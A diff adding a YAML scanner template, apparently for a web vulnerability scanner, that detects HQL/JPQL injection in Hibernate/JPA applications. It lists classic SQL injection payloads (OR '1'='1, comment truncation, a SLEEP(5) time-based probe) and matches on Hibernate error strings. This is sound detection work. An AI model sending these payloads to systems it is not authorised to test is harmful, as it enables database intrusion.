@@ -1,0 +1,38 @@
+id: sqli-orm-hql
+
+info:
+  name: 'ORM / HQL Injection (Hibernate / JPA)'
+  severity: 'high'
+  description: |
+    Hibernate HQL·JPQL에서 동적 쿼리 생성 시 발생하는 인젝션 탐지.
+    ORM을 사용해도 문자열 연결로 쿼리를 조립하면 동일하게 취약.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "test' OR '1'='1"
+  - "test'--"
+  - "admin'--"
+  - "' OR '1'='1"
+  - "test' AND SLEEP(5) AND '1'='1"
+  - "1 and 1=1"
+  - "1 and 1=2"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'org.hibernate'
+      - 'hibernateexception'
+      - 'querysyntaxexception'
+      - 'unexpected token'
+      - 'could not execute query'
+      - 'unexpected end of subtree'
+      - 'org.springframework.dao'
+      - 'javax.persistence'
+
+  - type: time
+    delay: 5
